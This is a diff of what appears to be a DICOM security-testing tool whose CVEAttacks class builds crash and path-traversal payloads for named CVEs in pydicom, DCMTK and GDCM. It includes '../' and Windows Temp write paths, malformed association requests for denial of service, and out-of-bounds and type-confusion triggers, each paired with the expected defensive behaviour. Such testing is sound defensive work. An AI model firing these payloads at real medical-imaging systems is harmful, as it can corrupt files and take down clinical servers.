             description='DICOMDIR ReferencedFileID escapes the root toward a '
                         'Windows temp write target',
             expected_behavior='FileSet must reject resolved paths outside the '
                               'File-set root',
             metadata={'cve': 'CVE-2026-32711', 'library': 'pydicom',
                       'fixed_in': '3.0.2 / 2.4.5', 'bug_class': 'path-traversal',
+                      'fileset_profile': 'STD-GEN-CD',
+                      'media_mutation': 'referenced-file-id',
+                      'media_attack': 'fileset_path_escape_windows',
+                      'delivery_hint': 'media',
+                      'payload_region': REGION_WHOLE_FILE,
                       'target_field': '(0004,1500) Referenced File ID',
-                      'referenced_file_id': ref}
+                      'referenced_file_id': ref,
+                      'traversal_payload': ref}
         ))
 
         # Test 3: deep traversal landing a write in a startup/web-root path.
@@ -5860,18 +7194,254 @@ class CVEAttacks:
         results.append(AttackResult(
             name='cve_2026_32711_03_deep_write_target',
             category='cve',
-            payload=_build_dicomdir(ref),
+            payload=build_dicomdir_traversal_payload(ref),
             description='DICOMDIR ReferencedFileID with a deep ".." chain to a '
                         'world-writable path for copy()/write()',
             expected_behavior='FileSet must reject resolved paths outside the '
                               'File-set root',
             metadata={'cve': 'CVE-2026-32711', 'library': 'pydicom',
                       'fixed_in': '3.0.2 / 2.4.5', 'bug_class': 'path-traversal',
+                      'fileset_profile': 'STD-GEN-CD',
+                      'media_mutation': 'referenced-file-id',
+                      'media_attack': 'fileset_path_escape_relative',
+                      'delivery_hint': 'media',
+                      'payload_region': REGION_WHOLE_FILE,
                       'target_field': '(0004,1500) Referenced File ID',
-                      'referenced_file_id': ref}
+                      'referenced_file_id': ref,
+                      'traversal_payload': ref}
         ))
 
         return results
+
+    # -------------------------------------------------------------------------
+    # CVE-2026-50003: DCMTK C-GET bit-preserving storage path traversal
+    # -------------------------------------------------------------------------
+
+    @staticmethod
+    def cve_2026_50003_dcmtk_cget_bit_preserving_traversal() -> List[AttackResult]:
+        """
+        CVE-2026-50003: a malicious C-GET SCP can push C-STORE sub-operations
+        whose bit-preserving filename escapes the client's chosen output root.
+
+        These are client-facing rogue-SCP seeds: run the black-box path with
+        ``c-scare rogue --mode cget --cget path-traversal`` or use the payloads
+        as grey-box network seeds for an instrumented DCMTK C-GET client.
+        """
+        sop_class = SECONDARY_CAPTURE_SOP_CLASS_UID
+
+        def _dataset(sop_instance_uid: str) -> bytes:
+            ds = Dataset()
+            ds / Element(0x0008, 0x0016, 'UI', sop_class)
+            ds / Element(0x0008, 0x0018, 'UI', sop_instance_uid)
+            ds / Element(0x0010, 0x0010, 'PN', 'CGET^Traversal')
+            ds / Element(0x0010, 0x0020, 'LO', 'CVE202650003')
+            ds / Element(0x0020, 0x000D, 'UI', '1.2.826.0.1.3680043.10.543.50003.1')
+            ds / Element(0x0020, 0x000E, 'UI', '1.2.826.0.1.3680043.10.543.50003.2')
+            ds / Element(0x0008, 0x0060, 'CS', 'OT')
+            return ds.encode(implicit_vr=True)
+
+        def _subop(sop_instance_uid: str) -> bytes:
+            return CVEAttacks._pdata(
+                1,
+                CVEAttacks._c_store_rq_command(sop_class, sop_instance_uid),
+                _dataset(sop_instance_uid),
+            )
+
+        rel = '../../../../../tmp/c-scare-cget'
+        abs_posix = '/tmp/c-scare-cget-absolute'
+        abs_windows = r'..\Windows\Temp\c-scare-cget-absolute'
+        common = {'cve': 'CVE-2026-50003', 'vendor': 'OFFIS DCMTK',
+                  'product': 'DCMTK <= 3.7.0', 'bug_class': 'path-traversal',
+                  'target_role': 'scu-client', 'protocol': 'C-GET/C-STORE',
+                  'dast': 'rogue-cget', 'greybox': 'network-client-seed',
+                  'rogue_mode': 'cget:path-traversal'}
+        return [
+            AttackResult(
+                name='cve_2026_50003_01_relative_cget_store_path',
+                category='cve',
+                payload=_subop(rel),
+                description='C-GET C-STORE sub-operation whose SOP Instance UID '
+                            'contains ../ components for bit-preserving storage',
+                expected_behavior='Client must reject or normalize storage '
+                                  'filenames so writes remain under the chosen output root',
+                metadata=dict(common, target_field='(0008,0018) SOP Instance UID',
+                              traversal_payload=rel,
+                              sop_class_uid=sop_class, sop_instance_uid=rel),
+            ),
+            AttackResult(
+                name='cve_2026_50003_02_absolute_cget_store_path',
+                category='cve',
+                payload=_subop(abs_posix),
+                description='C-GET C-STORE sub-operation using an absolute POSIX '
+                            'path as the bit-preserving storage name',
+                expected_behavior='Client must reject absolute paths supplied by '
+                                  'the peer during C-GET storage',
+                metadata=dict(common, target_field='(0008,0018) SOP Instance UID',
+                              traversal_payload=abs_posix,
+                              sop_class_uid=sop_class, sop_instance_uid=abs_posix),
+            ),
+            AttackResult(
+                name='cve_2026_50003_03_windows_absolute_cget_store_path',
+                category='cve',
+                payload=_subop(abs_windows),
+                description='C-GET C-STORE sub-operation using a Windows '
+                            'traversal path as the bit-preserving storage name',
+                expected_behavior='Client must reject backslash traversal '
+                                  'paths supplied by the peer during C-GET storage',
+                metadata=dict(common, target_field='(0008,0018) SOP Instance UID',
+                              traversal_payload=abs_windows,
+                              sop_class_uid=sop_class, sop_instance_uid=abs_windows),
+            ),
+        ]
+
+    # -------------------------------------------------------------------------
+    # CVE-2026-50254 / CVE-2026-35505: DCMTK storescp association leak DoS
+    # -------------------------------------------------------------------------
+
+    @staticmethod
+    def cve_2026_50254_dcmtk_storescp_connection_leak() -> List[AttackResult]:
+        """
+        CVE-2026-50254: unauthenticated crafted association requests leak memory
+        in DCMTK storescp/dcmnet cleanup paths. These are raw connection-request
+        DAST probes and AFLNet seeds.
+        """
+        sop_class = CT_IMAGE_STORAGE_SOP_CLASS_UID
+        role_uid = sop_class.encode('ascii')[:10]
+        truncated_role = CVEAttacks._ul_item(
+            0x54,
+            struct.pack('!H', len(sop_class)) + role_uid + b'\x01\x01',
+            declared_length=len(sop_class) + 4,
+        )
+        payload = CVEAttacks._associate_rq(
+            sop_class, called_ae='STORESCP', calling_ae='C_SCARE',
+            extra_user_items=truncated_role,
+        )
+        return [AttackResult(
+            name='cve_2026_50254_01_truncated_role_selection_assoc',
+            category='cve',
+            payload=payload,
+            description='storescp A-ASSOCIATE-RQ with a truncated SCP/SCU Role '
+                        'Selection sub-item that forces early association rejection',
+            expected_behavior='storescp must reject the association without leaking '
+                              'per-request allocations across repeated connections',
+            metadata={'cve': 'CVE-2026-50254', 'vendor': 'OFFIS DCMTK',
+                      'product': 'DCMTK <= 3.7.0', 'bug_class': 'memory-leak-dos',
+                      'target_role': 'scp-server', 'target_component': 'storescp/dcmnet',
+                      'protocol': 'A-ASSOCIATE-RQ', 'dast': 'raw-connection-request',
+                      'greybox': 'aflnet-seed', 'leak_probe': True},
+        )]
+
+    @staticmethod
+    def cve_2026_35505_dcmtk_association_cleanup_leak() -> List[AttackResult]:
+        """
+        CVE-2026-35505: repeated crafted association requests leak memory in
+        DCMTK single-process servers until the process is killed.
+        """
+        sop_class = CT_IMAGE_STORAGE_SOP_CLASS_UID
+        pc_body = bytes([1, 0, 0, 0])
+        pc_body += CVEAttacks._ul_item(0x30, VERIFICATION_SOP_CLASS_UID.encode('ascii'))
+        pc_body += CVEAttacks._ul_item(0x40, DEFAULT_TRANSFER_SYNTAX_UID.encode('ascii'))
+        duplicate_context = CVEAttacks._ul_item(0x20, pc_body)
+        payload = CVEAttacks._associate_rq(
+            sop_class, called_ae='STORESCP', calling_ae='C_SCARE',
+            extra_variable_items=duplicate_context,
+        )
+        return [AttackResult(
+            name='cve_2026_35505_01_duplicate_presentation_context_assoc',
+            category='cve',
+            payload=payload,
+            description='A-ASSOCIATE-RQ with duplicate Presentation Context ID 1 '
+                        'and conflicting abstract syntaxes',
+            expected_behavior='DCMTK server must reject the malformed association '
+                              'without leaking allocations over repeated attempts',
+            metadata={'cve': 'CVE-2026-35505', 'vendor': 'OFFIS DCMTK',
+                      'product': 'DCMTK <= 3.7.0', 'bug_class': 'memory-leak-dos',
+                      'target_role': 'scp-server', 'target_component': 'dcmnet',
+                      'protocol': 'A-ASSOCIATE-RQ', 'dast': 'raw-connection-request',
+                      'greybox': 'aflnet-seed', 'leak_probe': True},
+        )]
+
+    # -------------------------------------------------------------------------
+    # CVE-2026-52868 / CVE-2026-44628: DCMTK wlmscpfs worklist query issues
+    # -------------------------------------------------------------------------
+
+    @staticmethod
+    def cve_2026_52868_dcmtk_worklist_path_traversal() -> List[AttackResult]:
+        """
+        CVE-2026-52868: a worklist C-FIND request can escape the intended per-AE
+        filesystem worklist area and read records from another storage area.
+        """
+        def _identifier(station_ae: str) -> bytes:
+            ds = Dataset()
+            ds / Element(0x0010, 0x0010, 'PN', '')
+            ds / Element(0x0010, 0x0020, 'LO', '')
+            ds / Element(0x0008, 0x0060, 'CS', 'OT')
+            ds / Element(0x0040, 0x0001, 'AE', station_ae)
+            ds / Element(0x0040, 0x0002, 'DA', '')
+            ds / Element(0x0040, 0x0003, 'TM', '')
+            return ds.encode(implicit_vr=True)
+
+        cases = [
+            ('relative', '../RADIOLOGY', '../RADIOLOGY'),
+            ('windows', r'..\..\CARDIO', r'..\..\CARDIO'),
+        ]
+        results = []
+        for idx, (label, called_ae, station_ae) in enumerate(cases, 1):
+            identifier = _identifier(station_ae)
+            steps = CVEAttacks._mwl_cfind_steps(identifier, called_ae=called_ae,
+                                                message_id=idx)
+            payload = b''.join(steps)
+            results.append(AttackResult(
+                name=f'cve_2026_52868_{idx:02d}_{label}_worklist_area_escape',
+                category='cve',
+                payload=payload,
+                description='Modality Worklist C-FIND using path-like AE values '
+                            'to escape the configured per-AE worklist directory',
+                expected_behavior='wlmscpfs must canonicalize the resolved worklist '
+                                  'directory and keep it inside the configured AE root',
+                metadata={'cve': 'CVE-2026-52868', 'vendor': 'OFFIS DCMTK',
+                          'product': 'DCMTK <= 3.7.0', 'bug_class': 'path-traversal',
+                          'target_role': 'scp-server', 'target_component': 'wlmscpfs',
+                          'protocol': 'Modality Worklist C-FIND', 'dast': 'cfind-sequence',
+                          'greybox': 'aflnet-seed', 'steps': steps,
+                          'called_ae_title': called_ae,
+                          'target_field': 'Called AE Title / Scheduled Station AE Title',
+                          'scheduled_station_ae_title': station_ae},
+            ))
+        return results
+
+    @staticmethod
+    def cve_2026_44628_dcmtk_worklist_type_confusion() -> List[AttackResult]:
+        """
+        CVE-2026-44628: a single crafted Modality Worklist C-FIND can crash the
+        worklist server when a matching record is present. The trigger shape is
+        a type-confused Scheduled Procedure Step Sequence encoded as a scalar VR.
+        """
+        ds = Dataset()
+        ds / Element(0x0008, 0x0060, 'CS', 'OT')
+        ds / Element(0x0010, 0x0010, 'PN', '*')
+        ds / Element(0x0010, 0x0020, 'LO', '')
+        ds / Element(0x0040, 0x0001, 'AE', 'WORKLIST')
+        ds / Element.raw(0x00400100, b'LO', b'NOT_A_SEQUENCE')
+        identifier = ds.encode(implicit_vr=False)
+        steps = CVEAttacks._mwl_cfind_steps(
+            identifier, called_ae='WORKLIST',
+            transfer_syntax_uid=EXPLICIT_VR_LITTLE_ENDIAN_UID)
+        return [AttackResult(
+            name='cve_2026_44628_01_sps_sequence_as_scalar',
+            category='cve',
+            payload=b''.join(steps),
+            description='Modality Worklist C-FIND with Scheduled Procedure Step '
+                        'Sequence (0040,0100) encoded as scalar LO data',
+            expected_behavior='wlmscpfs must validate the element VR/type before '
+                              'using it as a sequence and must not crash',
+            metadata={'cve': 'CVE-2026-44628', 'vendor': 'OFFIS DCMTK',
+                      'product': 'DCMTK <= 3.7.0', 'bug_class': 'type-confusion',
+                      'target_role': 'scp-server', 'target_component': 'wlmscpfs',
+                      'protocol': 'Modality Worklist C-FIND', 'dast': 'cfind-sequence',
+                      'greybox': 'aflnet-seed', 'steps': steps,
+                      'target_field': '(0040,0100) Scheduled Procedure Step Sequence'},
+        )]
 
     # -------------------------------------------------------------------------
     # CVE-2022-2121: DCMTK NULL pointer dereference parsing a DICOM file
@@ -5931,6 +7501,7 @@ class CVEAttacks:
                               'fragment',
             metadata={'cve': 'CVE-2022-2121', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
+                      'transfer_syntax': '1.2.840.10008.1.2.4.50',
                       'structural_trigger': True, 'bug_class': 'null-deref'}
         ))
 
@@ -5943,20 +7514,30 @@ class CVEAttacks:
     @staticmethod
     def cve_2025_14607_bytestring_corruption() -> List[AttackResult]:
         """
-        CVE-2025-14607: memory corruption in
-        ``DcmByteString::makeDicomByteString`` (dcmdata/libsrc/dcbytstr.cc),
-        DCMTK <= 3.6.9. Reached through any byte-string VR element (CS, LO, SH,
-        PN, UI, DA, TM, ...) whose declared length is pathological — the
-        normalize/pad step then writes out of bounds.
+        CVE-2025-14607: memory corruption / out-of-bounds read in
+        ``DcmByteString::newValueField`` / ``makeDicomByteString``
+        (``dcmdata/libsrc/dcbytstr.cc``, DCMTK issue #1184, fixed in 3.7.0 by
+        commit ``4c0e5c10079392c594d6a7abd95dd78ac0aa556a``).
+
+        When a byte-string VR element (``LO``, ``CS``, ``PN``, ``SH``, ...) is
+        received with an illegal odd ``lengthField``, ``newValueField()``
+        allocated ``lengthField + 2`` bytes and set ``value[lengthField] = 0``
+        without initializing ``value[lengthField + 1] = 0``. After
+        ``postLoadValue()`` incremented ``lengthField`` to even,
+        ``makeDicomByteString()`` padded ``value[old_lengthField]`` with ``' '``,
+        overwriting the only NUL byte and leaving the string unterminated for
+        ``getString()`` / ``strlen()`` / ``strcpy()``.
 
         File-deliverable (DAST) and a DCMTK parse-track seed.
         """
         results = []
 
-        # Test 1: byte-string VR (LO) lying about a huge length (long form).
+        # Test 1: Study Description (LO) with an odd length (1 byte, 'A', no NUL)
+        # using a genuine 16-bit Explicit VR header (no bogus 32-bit reserved
+        # bytes that would read as length 0).
         ds = Dataset()
         ds._force_append(Element.raw(tag=0x00081030, vr=b'LO', value=b'A',
-                                     length=0xFFFFFFFE))  # Study Description
+                                     length=1))  # Study Description, odd length 1
         payload = DicomFile.build(
             ds.encode(implicit_vr=False),
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
@@ -5966,13 +7547,14 @@ class CVEAttacks:
             name='cve_2025_14607_01_huge_lo_length',
             category='cve',
             payload=payload,
-            description='Study Description (LO) declaring a near-UINT32_MAX length',
-            expected_behavior='String normalisation must bound-check the declared '
-                              'length',
+            description='Study Description (LO) with odd length=1 ("A") so '
+                        'pad-to-even overwrites value[1] without a NUL at value[2]',
+            expected_behavior='DcmByteString::newValueField must NUL-terminate '
+                              'both value[lengthField] and value[lengthField+1]',
             metadata={'cve': 'CVE-2025-14607', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
                       'bug_class': 'memory-corruption',
-                      'target_func': 'DcmByteString::makeDicomByteString'}
+                      'target_func': 'DcmByteString::newValueField / makeDicomByteString'}
         ))
 
         # Test 2: odd-length CS value — makeDicomByteString pads odd lengths to
@@ -5991,17 +7573,19 @@ class CVEAttacks:
             payload=payload,
             description='Modality (CS) with an odd declared length triggering '
                         'pad-to-even',
-            expected_behavior='Padding logic must not write past the buffer',
+            expected_behavior='Padding logic must not leave the string '
+                              'unterminated or write past the buffer',
             metadata={'cve': 'CVE-2025-14607', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
                       'bug_class': 'memory-corruption',
-                      'target_func': 'DcmByteString::makeDicomByteString'}
+                      'target_func': 'DcmByteString::newValueField / makeDicomByteString'}
         ))
 
-        # Test 3: PN value packed with separators and an over-declared length.
+        # Test 3: PN value packed with separators and an over-declared odd 16-bit
+        # length (0xFFFF) to stress both odd-length padding and short-read handling.
         ds = Dataset()
         ds._force_append(Element.raw(tag=0x00100010, vr=b'PN',
-                                     value=b'A^B^C^D^E', length=0xFFFE))
+                                     value=b'A^B^C^D^E', length=0xFFFF))
         payload = DicomFile.build(
             ds.encode(implicit_vr=False),
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
@@ -6011,35 +7595,40 @@ class CVEAttacks:
             name='cve_2025_14607_03_pn_overdeclared',
             category='cve',
             payload=payload,
-            description='Patient Name (PN) over-declaring its length',
+            description='Patient Name (PN) with odd 9-byte value and 0xFFFF '
+                        'over-declared 16-bit length',
             expected_behavior='String normalisation must bound-check the declared '
-                              'length',
+                              'length and NUL-terminate odd-length buffers',
             metadata={'cve': 'CVE-2025-14607', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
                       'bug_class': 'memory-corruption',
-                      'target_func': 'DcmByteString::makeDicomByteString'}
+                      'target_func': 'DcmByteString::newValueField / makeDicomByteString'}
         ))
 
         return results
 
     # -------------------------------------------------------------------------
-    # CVE-2024-47796: DCMTK determineMinMax improper array index -> OOB write
+    # CVE-2024-47796: DCMTK determineMinMax / nowindow OOB write
     # -------------------------------------------------------------------------
 
     @staticmethod
     def cve_2024_47796_determine_minmax_oob() -> List[AttackResult]:
         """
-        CVE-2024-47796: improper array-index validation in ``determineMinMax``
-        (dcmimgle), DCMTK 3.6.8 — a crafted image leads to an out-of-bounds
-        write while scanning pixel values for their min/max.
+        CVE-2024-47796 (TALOS-2024-2122, commit ``89a6e399f1e17d08``): improper
+        array-index validation in DCMTK ``dcmimgle`` (``DiMonoInputPixelTemplate``
+        / ``nowindow``, DCMTK 3.6.8) leading to an out-of-bounds write.
 
-        Structural triggers: inconsistent Bits Allocated / Bits Stored / High
-        Bit / pixel-count attributes make the min/max scan index outside the
-        pixel buffer. Reached through any dcmimgle front-end (dcm2pnm,
-        dcm2img); file-deliverable and a pixel grey-box seed.
+        When ``InputCount < Count`` (stored Pixel Data has fewer pixels than
+        ``Rows * Columns``), ``DiMonoInputPixelTemplate`` computed ``determineMinMax``
+        over the ``InputCount`` pixels and then zero-filled (``zeroMem``) the
+        remaining ``Count - InputCount`` pixels with ``0`` instead of
+        ``Modality->getAbsMinimum()``. When ``getAbsMinimum() > 0`` (e.g.
+        ``RescaleIntercept > 0``), the zero-filled tail holds values smaller
+        than ``AbsMinimum`` / ``MinValue``, so ``nowindow``'s LUT index
+        ``value - absmin`` underflows and writes before the allocated buffer.
         """
         def _img(bits_alloc, bits_stored, high_bit, pixel_repr, rows, cols,
-                 pixel_bytes):
+                 pixel_bytes, rescale_intercept=None, rescale_slope=None):
             ds = Dataset()
             ds / Element(0x0008, 0x0060, 'CS', 'OT')             # Modality
             ds / Element(0x0028, 0x0002, 'US', 1)                # Samples per Pixel
@@ -6050,6 +7639,10 @@ class CVEAttacks:
             ds / Element(0x0028, 0x0101, 'US', bits_stored)      # Bits Stored
             ds / Element(0x0028, 0x0102, 'US', high_bit)         # High Bit
             ds / Element(0x0028, 0x0103, 'US', pixel_repr)       # Pixel Representation
+            if rescale_intercept is not None:
+                ds / Element(0x0028, 0x1052, 'DS', str(rescale_intercept))
+            if rescale_slope is not None:
+                ds / Element(0x0028, 0x1053, 'DS', str(rescale_slope))
             ds / Element.raw(tag=0x7FE00010, vr=b'OW', value=pixel_bytes)
             return DicomFile.build(
                 ds.encode(implicit_vr=False),
@@ -6072,23 +7665,29 @@ class CVEAttacks:
             metadata={'cve': 'CVE-2024-47796', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
                       'structural_trigger': True, 'bug_class': 'oob-write',
-                      'target_func': 'determineMinMax'}
+                      'target_func': 'DiMonoInputPixelTemplate / determineMinMax'}
         ))
 
-        # Test 2: Rows*Columns claim far more pixels than Pixel Data provides —
-        # the min/max scan walks past the end of the buffer.
+        # Test 2: InputCount (8 pixels) < Count (64x64 = 4096 pixels) with
+        # RescaleIntercept=1024 and non-zero stored pixels so getAbsMinimum() is
+        # 1024 while zeroMem fills the tail with 0 (< AbsMinimum), underflowing
+        # the nowindow LUT index by -1024.
         results.append(AttackResult(
             name='cve_2024_47796_02_dimensions_exceed_pixels',
             category='cve',
             payload=_img(bits_alloc=16, bits_stored=16, high_bit=15,
-                         pixel_repr=0, rows=1024, cols=1024, pixel_bytes=b'\x00' * 16),
-            description='Rows*Columns=1M but only 16 bytes of Pixel Data',
-            expected_behavior='Renderer must bound the scan by the actual pixel '
-                              'buffer length',
+                         pixel_repr=0, rows=64, cols=64,
+                         pixel_bytes=b'\x10\x00' * 8,
+                         rescale_intercept=1024, rescale_slope=1),
+            description='Rows*Columns=4096 with 8 stored pixels and '
+                        'RescaleIntercept=1024 so zeroMem tail (0) < AbsMinimum '
+                        '(1024) underflows nowindow LUT indexing',
+            expected_behavior='Renderer must fill missing pixels with '
+                              'Modality->getAbsMinimum(), not 0',
             metadata={'cve': 'CVE-2024-47796', 'product': 'DCMTK',
                       'delivery_hint': 'cstore',
                       'structural_trigger': True, 'bug_class': 'oob-write',
-                      'target_func': 'determineMinMax'}
+                      'target_func': 'DiMonoInputPixelTemplate / nowindow'}
         ))
 
         return results
@@ -6164,10 +7763,38 @@ class CVEAttacks:
         The dataset is always encoded Explicit VR LE (only Pixel Data is
         compressed under an encapsulated transfer syntax), so the meta header
         advertises ``transfer_syntax`` while the element stream stays explicit.
+        Ensures the four core UIDs required by strict storage SCPs
+        (``SOPClassUID``, ``SOPInstanceUID``, ``StudyInstanceUID``, and
+        ``SeriesInstanceUID``) are present in ascending tag order in the dataset.
         """
+        effective_sop = sop_class or SECONDARY_CAPTURE_SOP_CLASS_UID
+        from .carrier import scan_dataset
+        scanned, tail = scan_dataset(dataset_bytes, implicit_vr=False,
+                                     little_endian=True)
+        existing_tags = {e.tag for e in scanned}
+        required = [
+            (0x00080016, Element(0x0008, 0x0016, 'UI', effective_sop).encode()),
+            (0x00080018, Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode()),
+            (0x0020000D, Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode()),
+            (0x0020000E, Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode()),
+        ]
+        missing = [(tag, blob) for tag, blob in required
+                   if tag not in existing_tags]
+        if missing and scanned:
+            out = bytearray()
+            pending = list(missing)
+            for elem in scanned:
+                while pending and pending[0][0] < elem.tag:
+                    out += pending.pop(0)[1]
+                out += dataset_bytes[elem.start:elem.end]
+            for _tag, blob in pending:
+                out += blob
+            out += dataset_bytes[tail:]
+            dataset_bytes = bytes(out)
+
         df = DicomFile()
         df.set_meta(
-            sop_class_uid=sop_class or SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_class_uid=effective_sop,
             sop_instance_uid='1.2.3.4.5',
             transfer_syntax=transfer_syntax,
         )
@@ -6337,6 +7964,8 @@ class CVEAttacks:
                             'offset slots exist',
                 expected_behavior='RLE decoder must reject NumberOfSegments > 15',
                 metadata={'cve': 'CVE-2025-48429', 'library': 'GDCM',
+                          'delivery_hint': 'cstore',
+                          'transfer_syntax': RLE_LOSSLESS,
                           'bug_class': 'oob-read',
                           'target_func': 'RLECodec::DecodeByStreams',
                           'target_field': 'RLE header NumberOfSegments'}
@@ -6397,6 +8026,8 @@ class CVEAttacks:
             expected_behavior='Decoder must reconcile SIZ dimensions with the '
                               'DICOM Rows/Columns before allocating',
             metadata={'cve': 'CVE-2024-22373', 'library': 'GDCM',
+                      'delivery_hint': 'cstore',
+                      'transfer_syntax': JPEG2000,
                       'bug_class': 'oob-write',
                       'target_func': 'JPEG2000Codec::DecodeByStreamsCommon',
                       'target_field': 'JPEG2000 SIZ Xsiz/Ysiz vs (0028,0010/0011)'}
@@ -6448,23 +8079,34 @@ class CVEAttacks:
     @staticmethod
     def cve_2025_11266_gdcm_encapsulated_fragment_underflow() -> List[AttackResult]:
         """
-        CVE-2025-11266: out-of-bounds write in GDCM encapsulated Pixel Data
-        fragment handling (≤ 3.0.24; fixed 3.2.2).
+        CVE-2025-11266 (CISA ICSMA-25-345-01 / CERT/CC VU#591834.1, GDCM commit
+        ``5829c95c8ac3afa9a3a3413675e948959c28a789``): unsigned integer
+        underflow in ``gdcm::SequenceOfFragments::ReadValue``
+        (``gdcmSequenceOfFragments.h`` line 237, GDCM <= 3.0.24; fixed 3.2.2).
 
-        An unsigned-integer underflow in fragment / Basic Offset Table index
-        arithmetic (a declared length/offset larger than the data, so
-        ``len - offset`` wraps to a huge value) drives a bad index. We pair an
-        oversized Basic Offset Table entry with an undersized fragment so the
-        BOT-relative arithmetic underflows.
+        When reading encapsulated ``(7FE0,0010)`` fragments, if a fragment item
+        throws in ``Fragment::Read`` because its tag is not ``(FFFE,E000)`` or
+        ``(FFFE,E0DD)``, the ``catch (Exception&)`` LEICA/WSI recovery branch
+        checks ``(frag.GetTag().GetGroup() & 0x00ff) == 0x00e0 &&
+        (frag.GetTag().GetElement() & 0xff00) == 0x0000`` and strips 3 bytes
+        from the preceding fragment via ``bv->GetLength() - 3`` without checking
+        ``bv->GetLength() >= 3``. A preceding 2-byte fragment (``VL = 2``)
+        underflows ``2 - 3`` to ``0xFFFFFFFF``, indexing ``a[0xFFFFFFFF]`` and
+        calling ``SetByteValue(bv->GetPointer(), 0xFFFFFFFF)``.
         """
         JPEG_BASELINE = '1.2.840.10008.1.2.4.50'
-        epd = EncapsulatedPixelData(transfer_syntax=JPEG_BASELINE)
-        # Basic Offset Table claims a fragment at offset 0xFFFFFFF0, far past the
-        # single tiny fragment that follows → offset - actual underflows.
-        epd.set_offset_table_raw(struct.pack('<I', 0xFFFFFFF0))
-        epd.add_fragment(b'\xFF\xD8\xFF\xD9')  # 4-byte "JPEG" SOI+EOI
+        # Empty Basic Offset Table (FFFE,E000) len=0 + 2-byte fragment (FFFE,E000)
+        # len=2 ('\xff\xd8') + malformed fragment tag (00E0,0001) len=4 that
+        # triggers the LEICA/WSI #3 catch branch on the preceding 2-byte fragment,
+        # closed by Sequence Delimitation Item (FFFE,E0DD) len=0.
+        encap = (
+            struct.pack('<HHI', 0xFFFE, 0xE000, 0)
+            + struct.pack('<HHI', 0xFFFE, 0xE000, 2) + b'\xFF\xD8'
+            + struct.pack('<HHI', 0x00E0, 0x0001, 4) + b'\xFE\xFF\x00\xE0'
+            + struct.pack('<HHI', 0xFFFE, 0xE0DD, 0)
+        )
         pixel_elem = Element.raw(tag=0x7FE00010, vr='OB',
-                                 value=epd.encode(), length=0xFFFFFFFF)
+                                 value=encap, length=0xFFFFFFFF)
         elems = [
             Element(0x0028, 0x0002, 'US', 1),
             Element(0x0028, 0x0004, 'CS', 'MONOCHROME2'),
@@ -6480,13 +8122,16 @@ class CVEAttacks:
             name='cve_2025_11266_01_bot_offset_underflow',
             category='cve',
             payload=CVEAttacks._image_part10(CVEAttacks._ds_bytes(elems), JPEG_BASELINE),
-            description='Basic Offset Table entry (0xFFFFFFF0) far exceeds the '
-                        '4-byte fragment, underflowing index arithmetic',
-            expected_behavior='Fragment indexing must use overflow-safe '
-                              'arithmetic and validate BOT offsets',
+            description='Encapsulated Pixel Data with a 2-byte fragment followed '
+                        'by tag (00E0,0001), underflowing bv->GetLength() - 3 '
+                        '(2 - 3 = 0xFFFFFFFF) in SequenceOfFragments::ReadValue',
+            expected_behavior='SequenceOfFragments::ReadValue must verify '
+                              'bv->GetLength() >= 3 before subtracting 3',
             metadata={'cve': 'CVE-2025-11266', 'library': 'GDCM',
+                      'advisory': 'ICSMA-25-345-01',
                       'bug_class': 'integer-underflow',
-                      'target_field': 'encapsulated Basic Offset Table / fragment'}
+                      'target_func': 'gdcm::SequenceOfFragments::ReadValue',
+                      'target_field': 'encapsulated Pixel Data fragment length < 3 + (00E0,00xx) tag'}
         )]
 
     @staticmethod
@@ -6573,10 +8218,85 @@ class CVEAttacks:
                                   'casting to a sequence',
                 metadata={'cve': 'CVE-2024-28130', 'product': 'DCMTK',
                           'delivery_hint': 'cstore',
+                          'transfer_syntax': EXPLICIT_LE,
                           'bug_class': 'type-confusion',
                           'target_func': 'DVPSSoftcopyVOI_PList::createFromImage',
                           'target_field': '(0028,3010) VOI LUT Sequence'}
             ))
+
+        # DCMTK 3.6.6 DVPSSoftcopyVOI_PList::read (dcmpstat/libsrc/dvpssvl.cc:75)
+        # performs the same unchecked (DcmSequenceOfItems *)stack.top() cast on
+        # Softcopy VOI LUT Sequence (0028,3110).
+        softcopy_elems = [
+            Element(0x0028, 0x0002, 'US', 1),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2'),
+            Element(0x0028, 0x0010, 'US', 4),
+            Element(0x0028, 0x0011, 'US', 4),
+            Element(0x0028, 0x0100, 'US', 16),
+            Element(0x0028, 0x0101, 'US', 16),
+            Element(0x0028, 0x0102, 'US', 15),
+            Element(0x0028, 0x0103, 'US', 0),
+            Element.raw(tag=0x00283110, vr=b'LO', value=b'NOT_A_SEQUENCE_OBJECT'),
+            Element.raw(tag=0x7FE00010, vr='OW', value=b'\x00' * 32),
+        ]
+        results.append(AttackResult(
+            name='cve_2024_28130_softcopy_voi_lut_not_sequence',
+            category='cve',
+            payload=CVEAttacks._image_part10(CVEAttacks._ds_bytes(softcopy_elems),
+                                             EXPLICIT_LE),
+            description='Softcopy VOI LUT Sequence (0028,3110) encoded as LO '
+                        'instead of SQ (DVPSSoftcopyVOI_PList::read cast)',
+            expected_behavior='dcmpstat must type-check (0028,3110) before '
+                              'casting to DcmSequenceOfItems*',
+            metadata={'cve': 'CVE-2024-28130', 'product': 'DCMTK',
+                      'delivery_hint': 'cstore',
+                      'transfer_syntax': EXPLICIT_LE,
+                      'bug_class': 'type-confusion',
+                      'target_func': 'DVPSSoftcopyVOI_PList::read',
+                      'target_field': '(0028,3110) Softcopy VOI LUT Sequence'}
+        ))
+
+        # DCMTK 3.6.6 DVPSSoftcopyVOI_PList::createFromImage (dvpssvl.cc:243-255)
+        # also casts inner VOI LUT Sequence item elements (0028,3002) LUT
+        # Descriptor and (0028,3006) LUT Data via *((DcmUnsignedShort *)(stack.top()))
+        # and (0028,3004) LUT Explanation via *((DcmLongString *)(stack.top())).
+        inner_item_body = CVEAttacks._ds_bytes([
+            Element.raw(tag=0x00283002, vr=b'LO', value=b'WRONG_VR_DESC___'),
+            Element.raw(tag=0x00283004, vr=b'US', value=b'\x41\x41'),
